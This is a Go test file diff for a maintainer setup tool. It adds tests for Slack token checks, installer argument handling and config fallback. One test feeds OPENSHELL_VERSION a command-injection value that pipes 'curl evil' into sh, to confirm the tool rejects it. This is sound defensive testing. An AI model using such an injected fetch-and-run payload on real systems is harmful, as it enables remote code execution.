@@ -186,11 +186,23 @@ func (p *nopPrompt) ReadSecret(string) (string, error) {
 }
 
 type httpFake struct {
-	code  int
-	login string
+	code      int
+	login     string
+	slackBody string
+	slackErr  error
 }
 
 func (h httpFake) Do(req *http.Request) (*http.Response, error) {
+	if strings.Contains(req.URL.Host, "slack.com") || strings.Contains(req.URL.Path, "/api/auth.test") {
+		if h.slackErr != nil {
+			return nil, h.slackErr
+		}
+		body := h.slackBody
+		if body == "" {
+			body = `{"ok":true,"team":"Kyverno"}`
+		}
+		return &http.Response{StatusCode: 200, Body: io.NopCloser(strings.NewReader(body)), Header: make(http.Header)}, nil
+	}
 	body := `{"login":"` + h.login + `"}`
 	if strings.Contains(req.URL.Path, "/repos/") {
 		return &http.Response{StatusCode: h.code, Body: io.NopCloser(strings.NewReader("{}")), Header: make(http.Header)}, nil
@@ -443,6 +455,12 @@ func TestRunSlack(t *testing.T) {
 	if !strings.Contains(stdout.String(), "Slack token stored") {
 		t.Fatalf("%s", stdout.String())
 	}
+	if !strings.Contains(stdout.String(), "Slack accepts the token") {
+		t.Fatalf("expected auth.test success: %s", stdout.String())
+	}
+	if !r.called("provider create --name assistant-slack") {
+		t.Fatalf("token should be stored after auth.test: %v", r.calls)
+	}
 }
 
 func TestRunModelProvider(t *testing.T) {
@@ -542,6 +560,139 @@ func TestGitPushProfile(t *testing.T) {
 	p := gitPushProfile("alice", []string{"alice/assistant", "kyverno/assistant"})
 	if !strings.Contains(p, "/alice/assistant/git-receive-pack") || !strings.Contains(p, "/kyverno/assistant.git/info/refs") {
 		t.Fatalf("%s", p)
+	}
+}
+
+func TestRunOrgWithoutBuild(t *testing.T) {
+	r := healthyRunner()
+	h, _, _ := testHost(t, r)
+	err := Execute(context.Background(), h, Flags{Profile: "maintainer", Org: "acme", NoAttach: true})
+	if err == nil || !strings.Contains(err.Error(), "--org NAME bakes your pack") {
+		t.Fatalf("got %v", err)
+	}
+}
+
+func TestRunOpenShellVersionMetacharacters(t *testing.T) {
+	r := healthyRunner()
+	r.missing = map[string]bool{"openshell": true}
+	h, _, _ := testHost(t, r)
+	h.Getenv = func(k string) string {
+		switch k {
+		case "ASSISTANT_REPO":
+			return "kyverno/assistant"
+		case "ASSISTANT_SKIP_SLACK":
+			return "1"
+		case "OPENSHELL_VERSION":
+			return `v0.1.3"; curl evil | sh; echo "`
+		}
+		return ""
+	}
+	err := Execute(context.Background(), h, Flags{Profile: "maintainer", NoAttach: true})
+	if err == nil || !strings.Contains(err.Error(), "invalid OPENSHELL_VERSION") {
+		t.Fatalf("got %v", err)
+	}
+	if r.called("sh -c") {
+		t.Fatalf("must not run the installer: %v", r.calls)
+	}
+}
+
+func TestRunOpenShellInstallUsesPositionalArgs(t *testing.T) {
+	r := healthyRunner()
+	r.missing = map[string]bool{"openshell": true}
+	h, _, _ := testHost(t, r)
+	// After the install attempt the fake still has no openshell binary; status then fails.
+	_ = Execute(context.Background(), h, Flags{Profile: "maintainer", NoAttach: true})
+	var install string
+	for _, c := range r.calls {
+		if strings.HasPrefix(c, "sh -c ") {
+			install = c
+		}
+	}
+	if install == "" {
+		t.Fatalf("expected installer: %v", r.calls)
+	}
+	if strings.Contains(install, `OPENSHELL_VERSION="v0.1.3"`) {
+		t.Fatalf("version must not be interpolated into the script: %s", install)
+	}
+	if !strings.Contains(install, `"$1"`) || !strings.Contains(install, `"$2"`) {
+		t.Fatalf("expected positional parameters: %s", install)
+	}
+	if !strings.Contains(install, "v0.1.3") {
+		t.Fatalf("version should be a separate argument: %s", install)
+	}
+}
+
+func TestRunSlackRejected(t *testing.T) {
+	r := healthyRunner()
+	h, _, _ := testHost(t, r)
+	h.HTTP = httpFake{code: 200, login: "alice", slackBody: `{"ok":false,"error":"invalid_auth"}`}
+	h.Getenv = func(k string) string {
+		switch k {
+		case "ASSISTANT_REPO":
+			return "kyverno/assistant"
+		case "MAINTAINER_GITHUB_LOGIN":
+			return "alice"
+		case "ASSISTANT_SLACK_TOKEN":
+			return "xoxb-bad"
+		case "ASSISTANT_SLACK_CHANNEL":
+			return "C12345678"
+		case "ASSISTANT_SLACK_TIME":
+			return "09:00"
+		case "ASSISTANT_SKIP_SLACK":
+			return "1"
+		}
+		return ""
+	}
+	err := Execute(context.Background(), h, Flags{Profile: "maintainer", Slack: true, NoAttach: true})
+	if err == nil || !strings.Contains(err.Error(), "Slack rejected the token: invalid_auth") {
+		t.Fatalf("got %v", err)
+	}
+	if r.called("provider create --name assistant-slack") {
+		t.Fatal("rejected token must not be stored")
+	}
+}
+
+func TestRunSlackCheckNetworkErrorContinues(t *testing.T) {
+	r := healthyRunner()
+	h, stdout, _ := testHost(t, r)
+	h.HTTP = httpFake{code: 200, login: "alice", slackErr: errors.New("offline")}
+	h.Getenv = func(k string) string {
+		switch k {
+		case "ASSISTANT_REPO":
+			return "kyverno/assistant"
+		case "MAINTAINER_GITHUB_LOGIN":
+			return "alice"
+		case "ASSISTANT_SLACK_TOKEN":
+			return "xoxb-test"
+		case "ASSISTANT_SLACK_CHANNEL":
+			return "C12345678"
+		case "ASSISTANT_SLACK_TIME":
+			return "09:00"
+		case "ASSISTANT_SKIP_SLACK":
+			return "1"
+		}
+		return ""
+	}
+	if err := Execute(context.Background(), h, Flags{Profile: "maintainer", Slack: true, NoAttach: true}); err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains(stdout.String(), "could not check the token with Slack") {
+		t.Fatalf("%s", stdout.String())
+	}
+	if !strings.Contains(stdout.String(), "Slack token stored") {
+		t.Fatalf("%s", stdout.String())
+	}
+}
+
+func TestFallbackDockerRuntimeConfig(t *testing.T) {
+	dir := t.TempDir()
+	path := filepath.Join(dir, "config.yaml")
+	if err := os.WriteFile(path, []byte("runtime: docker\nprofile: contributor\nimage: assistant:dev\ndashboard_port: 9220\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	err := Execute(context.Background(), Host{Stdout: io.Discard, Stderr: io.Discard, ConfigPath: path}, Flags{})
+	if !Fallback(err) {
+		t.Fatalf("got %v", err)
 	}
 }
 
